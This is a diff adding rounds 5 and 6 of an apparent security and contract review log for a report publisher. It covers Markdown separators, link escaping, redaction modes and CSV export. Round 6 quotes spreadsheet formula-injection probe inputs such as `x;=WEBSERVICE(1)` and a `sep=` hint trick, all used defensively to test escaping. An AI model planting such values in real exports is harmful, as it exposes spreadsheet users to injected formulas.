+- The fix report's three points: settled as the lead ruled, (1) by 5F2 = 5R4, (2) by 5R1 and (3) by 5R6.
+- Left for the lead (routed in "The lead's routing"): `prereg_diff` returns its lines joined by a line break
+  (engine/state.py:335), so a `locked` key's own line break cannot be told from a line end in its output, and M5-11 needs
+  each path before that join to write the break as a space (5F3); engine/state.py is M3a's, its M5 additions M5-10's
+  (M3a.md:108; M5a.md:730), not M5-11's. Split at its line breaks instead, the text turns such a key into one more line of
+  the deviations list, which round 5's probe shows stays contained: a part that starts with three backticks opens a fence
+  that ends with its own list item ([2, 3]), and the next line and the base text parse as before.
+- Also read: the lead's round-5 rulings; close_r4.json whole; fix_r4_report.txt; M5a.md:455-500 and :4279-4294;
+  M5b.md:174-233 and a grep for the card; M4b.md:700-715 and :860-880; a grep of wt_dc5's docs/contracts/ for
+  engine/state.py; wt_dc5's agents/charters/reporter.md whole,
+  engine/runtime.py:530-570, tools/builtin.py:90-124, artifacts/registry.py:125-139, checks/models.py:148-161,
+  engine/state.py:296-337, plan/ir.py:118-129 and :370-385, gateway/cards.py:1-16 and :288-319,
+  gateway/outbox_consumer.py:292-303 and redact.py:60-109; wt_sec's media.py whole, publisher.py:1-110, :275-304 and
+  :430-669, gateway/cards.py (its diff against wt_dc5's) and gateway/outbox_consumer.py:1-40 and :295-354.
+- git, read-only: in wt_sec `git status --short`, `git log --oneline -3`, `git branch --show-current` and
+  `git diff -- docs/contracts/M4b.md`.
+- Ran (python -B, `PYTHONDONTWRITEBYTECODE=1`, TMP, TEMP and TMPDIR in the scratchpad's tmp, fed on stdin; one probe read
+  wt_sec's media.py source; nothing written): the CSV probe; the blocks-first and fence probe; the list-item fence probe;
+  the blank-line probe.
+- Not verified: M5-2's, M5-4's and M5-11's code (not built), so the fail-closed case, the card's marker and the count M5-2
+  gives (H) as they will be built; the live fix's next round (not written when read) and its tests; what Excel,
+  LibreOffice or Google Sheets do with these inputs; whether Telegram detects a URL in a plain-text card, or a PDF viewer on
+  the PC or the S21 one in code text.
+
+**Round 6: the close checks' 6S1 to 6S3, 5C1 and 5C2.** Two close checks of this text, closer 0 (security: 6S1 to 6S3) and
+closer 1 (contract: 5C1, 5C2), raised five findings: no blocker or major, three minors (6S1, 6S2, 5C1) and two nits (6S3,
+5C2); both found every id of round 5 applied as the lead ruled. The lead ruled on each (2026-11-17, round 6, the last before
+the commit). Each was checked against the venv's libraries, wt_dc5 (5f2a741) and the live fix's worktree (wt_sec, read
+only, as it stood) before it was applied. Read-only; nothing written but this text; no network, no Docker, no uv.
+- 6S1 (minor). Checked: M5b.md:189-197 (the checks block's `- ` lines, its `None.` line and the `[check:<sha12>]` suffix;
+  the deviations block's `- ` lines); the live fix's `limitations_block` (a blockquote, then a blank line). This round's
+  probes (markdown-it-py 4.3.0, the commonmark preset plus table, html on and off), with the limitations block, the checks
+  block and, in a second set, the deviations block, each followed by a blank line: without the separator a first line
+  `- x` is a second `li` of the last block's `ul`, and a first line indented by two or by four spaces a second `p` of its
+  last `li`, the four-space line's link live (alone it is code); with `---` and a blank line between, every list closes
+  before the `hr`, the tokens after it equal the base text's own with the line maps shifted, and the render is the blocks'
+  render followed by the base text's alone, for a first line `- x`, one indented by two, four or six spaces, `===`, a
+  table and a check-like `- ` line, and `<!-- x` after `Intro.` still starts its `html_block` after the `hr`. `None.` then
+  `---` renders `<h2>None.</h2>`, and with a blank line between, `<p>None.</p>` and an `hr`, so the last block's blank line
+  keeps the separator a separator. A base-text definition `[check:0123456789ab]: #claim-g` makes the unescaped suffix a
+  link, with the separator too; escaped, the check line holds one text child and renders `[check:0123456789ab]`. The
+  fail-closed shape (the blocks, the separator, the marker line) parses with no raw-HTML token, link or image, html on or
+  off. The step, check and gate id patterns and `owner:<n>` hold no `[` (plan/ir.py:30, :40, :44, :52). M5a.md:842 allows
+  `hr`, and nh3 0.3.7 kept it. Applied in ruling 16 (its head, the T2 call, the blocks-first bullet with its separator and
+  tests, the escaping bullet, its Routing), the Not M5-5's list and "The lead's routing". Reworded with it: the blank-line
+  sentence, since the separator is now the line after the last block. Added beyond the ruling: the escaping bullet's
+  M5-11 test gains a base text that defines the suffix's label.
+- 6S2 (minor). Checked: the fail-closed mentions closer 0 listed, and rulings 5, 15 and 25, whose renderer degradations
+  each append `service.degraded {service: renderer, reason: ...}` with actor `service:publisher` and add a banner;
+  M5b.md:168-172 (M5-12's banner list, `result_t1_card` at T2). Applied in ruling 16 (its head, the blocks-first bullet and
+  its test, the re-check's pointer, its Routing), the Not M5-5's list and "The lead's routing" (M5-12's banners).
+- 6S3 (nit). Applied in "A URL in code, in the PDF" in the lead's words; its not-verified sentence names text viewers too.
+- 5C1 (minor). Checked: the live fix's media.py as written at 22:01, unchanged since round 5 (a hint only from a first line
+  of exactly lowercase `sep=` and one character; a line ends at CRLF, LF or a lone CR; no NUL test). This round's probe,
+  that function run from its source text: `sep==` then `a,=1+1` gives `sep='=` then `a,'=1+1`; `SEP==` then
+  `x;=WEBSERVICE(1)`, with CRLF, gives `x;'=WEBSERVICE(1)`, no hint being read; a first line `sep=` names nothing. The same
+  source with a NUL test and the any-case grammar patched in, refusing a hint of `'` or `=` and a first line of exactly
+  `sep=`, gives `None` for those three, for `SEP=` with CRLF and for a lone `sep=` line, and every earlier input of ruling
+  23's test row gives the bytes the row states. Applied in ruling 23 (the hint bullet, the builder's clause, the test row,
+  the owners bullet), the routing, "The lead's routing" and the CSV residual; the live fix's next round builds it with the
+  two earlier cases.
+- 5C2 (nit). Checked: the live fix's `_write`: a `PublishConflict` skips a file before `written` gets it, and the card's
+  body is the first report in `written`. Applied in ruling 25's re-check bullet, at the card clause 5C2's fix names
+  (rev17.r5.md:993-994), with the Not M5-5's list and "The lead's routing" following. The lead's "card bullet" is read as
+  that clause: the card bullet itself (rev17.r5.md:1000-1015) holds no per-report text for the words to replace, and "for
+  that report" needs the re-check's report.
+- Also read: the lead's round-6 rulings; close_r5.json whole; this text whole; M5b.md:160-234; M4b.md:698-712;
+  M5a.md:815-849; wt_dc5's plan/ir.py:28-67 and a grep of src/ for the id patterns; wt_sec's media.py whole,
+  publisher.py:280-295 and :608-655, and the file times of its artifacts/ folder.
+- git: none was run.
+- Ran (python -B, `PYTHONDONTWRITEBYTECODE=1`, TMP, TEMP and TMPDIR in the scratchpad's tmp, fed on stdin; one probe read
+  wt_sec's media.py source and ran it with `exec`, importing nothing from either tree; nothing written): the separator
+  probe, the no-separator render, the suffix and fail-closed probe, the `None.` probe and the CSV probe.
+- Not verified: M5-2's and M5-11's code (not built), so the separator, the escaped suffix and `report_unclean` as they will
+  be built; the live fix's next round (not written when read) and its tests; what Excel, LibreOffice or Google Sheets do
+  with `sep='=`, `sep==` or a bare `sep=`; whether a PDF or text viewer on the PC or the S21 links a URL in code text.
+
+**Erratum (the lead, 2026-11-17, before the commit).** The live security fix's round 4, on the lead's ruling of the same
+day, removes the publisher's `REDACTED_SENT`: under `redacted` a run now fails closed as under `local_only`, so the outbox
+sends no report text and no document, and the result card names the files kept on the PC. Ruling 26's `redacted` bullet
+(round 5's ruling on 5R3) extended `REDACTED_SENT` with M5-11's renders; it now follows the fix: the renders stay on the PC
+under `redacted`, and M5-11's test is that a `redacted` T2 publish enqueues no `tg.document`. The routing, the list of what
+M5-5 does not own and the lead's routing say the same. Loosening the rule is the owner's decision (`redacted-chat`, on the
+cockpit with the fix's deploy); a later revision names any kinds sent then. No other ruling changes.
